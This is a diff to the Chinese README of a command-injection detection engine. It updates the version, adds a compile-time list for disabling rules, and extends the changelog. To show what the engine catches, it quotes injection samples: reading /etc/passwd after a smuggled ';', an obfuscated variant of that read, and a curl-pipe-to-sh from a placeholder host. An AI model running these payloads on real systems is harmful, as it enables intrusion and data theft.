@@ -1,4 +1,4 @@
-# cmdi — 高性能命令注入检测引擎（V4.0.0，规则即代码）
+# cmdi — 高性能命令注入检测引擎（V4.1.0，规则即代码）
 
 [![CI](https://github.com/lnanyue/cmdi/actions/workflows/ci.yml/badge.svg)](https://github.com/lnanyue/cmdi/actions/workflows/ci.yml)
 
@@ -74,7 +74,7 @@ make clean
 CLI：
 
 ```bash
-./build/cmdi --version                    # cmdi 4.0.0 (api 5)
+./build/cmdi --version                    # cmdi 4.1.0 (api 6)
 ./build/cmdi --info                       # 引擎信息（版本/规则数/规则表大小）
 ./build/cmdi --selftest                   # 自测（用例取自 $CMDI_SELFTEST_TSV 或 tests/selftest.tsv）
 ./build/cmdi -e '127.0.0.1; cat /etc/passwd'   # 单条评估（支持 \n \t \\ 转义）
@@ -99,7 +99,7 @@ echo 'curl http://evil.example/x.sh | sh' | ./build/cmdi_demo -i
 内置用例输出示例：
 
 ```
-cmdi demo | engine 4.0.0 | api 5 | rules 437 (compiled-in)
+cmdi demo | engine 4.1.0 | api 6 | rules 437 (disabled 0)
 
 [PASS] BLOCK HIGH     score=125 cmd=cat        reason=CMD_ARG_MATRIX_MATCH         syn=- | 127.0.0.1; cat /etc/passwd
 [PASS] BLOCK HIGH     score=125 cmd=cat        reason=CMD_ARG_MATRIX_MATCH         syn=ANSI_DECODE | $'\143\141\164' /etc/passwd
@@ -262,6 +262,16 @@ RW("cat", 35, CAT_FILE_READ, [ARG_PATH_SYS] = 3, [ARG_OPT_EXEC] = 1),
 
 评分配置同样在 `cmdi_rules_data.c` 的 `cmdi_cfg` 中：`feat_flags`、`weight_lut[4]`、`adj_matrix[16][16]`、`obf_unknown_cmd`、`redirect_base`、`encoded_score`、`decode_max_depth`。
 
+**启用/禁用开关**（文件顶部 `cmdi_disabled_rules`）：把要禁用的命令名加入列表（小写全名精确匹配），重新编译生效；`cmdi --info` 会显示 `disabled=N`：
+
+```c
+const char *const cmdi_disabled_rules[] = {
+    "wget",   /* 禁用 wget 规则 */
+};
+```
+
+语义：被禁用的命令**不再按已收录规则计分**（基础分/邻接链/参数档位全部失效），但仍落入"未知命令"逻辑——在已执行上下文 + 敏感实参证据下给低分（如 `; wget http://x`→65，`wget http://x`→28），避免"禁用一条规则就把高危 payload 变成 0 分"。默认为空表（全启用）。
+
 修改流程：编辑 `src/cmdi_rules_data.c` → `make all` → `make test && make eval`。自测用例在 `tests/selftest.tsv`（`kind=eval`，6 列 TAB 分隔，`min/max` 为期望 score 区间），改规则后按需补充/调整用例。
 
 ## 8. 已知残余面
@@ -272,6 +282,7 @@ V3 已覆盖：八进制 ANSI-C（`$'\143\141\164'`）、变量拼命令名（`c
 
 ## 9. 版本与变更记录
 
+- **V4.1.0（2027-01-01）**：规则启用/禁用开关——`cmdi_rules_data.c` 顶部 `cmdi_disabled_rules` 列表（编译期开关），禁用命令退化为"未知命令"逻辑；`cmdi_minfo_t` 新增 `disabled_count`（API 版本 6，版本 4.1.0）；CLI `--info` 与 demo 头部显示禁用数。
 - **V4.0.0（2027-01-01）**：**规则即代码**——移除 YAML 规则源与二进制规则包（`rules/rules.yaml`、`rules/cmdi_rules.blob`、`tools/rulec.py`、运行期加载器 `src/cmdi_ruleset.c`），437 条命令规则表与评分配置改为 C 表项 `src/cmdi_rules_data.c` + 二分查表 `src/cmdi_rules.c` 直接编译进引擎库；公共 API 收敛为 5 个符号（`cmdi_eval` 不再接收规则集句柄，移除加载/释放/状态码接口，API 版本 5）；CLI 移除 `-r`，自测用例迁移至 `tests/selftest.tsv`（61 条 eval，移除 7 条 blob 完整性用例）。
 - **V3.6.0（2027-01-01）**：仓库收敛为**只做引擎**——移除 WAF HTTP 适配层（`waf/`、`include/cmdi_http.h`）、检测服务（`service/`）及 HTTP 基准；CLI 移除 `--http`/`--fuzz-http`；新增 `demo/cmdi_demo.c`（`make demo`）；引擎 API/ABI（API 4）与规则包（v3，437 条）不变。
 - **V3.5.2（2027-01-01）**：全仓 C 函数圈复杂度治理（405 → 0 个超限，CCN ≤16，均值 6.45）；解析器 `LEX_TBL[256]` 查表分派、公共助手复用；修复查表后未闭合 `!` 死循环。
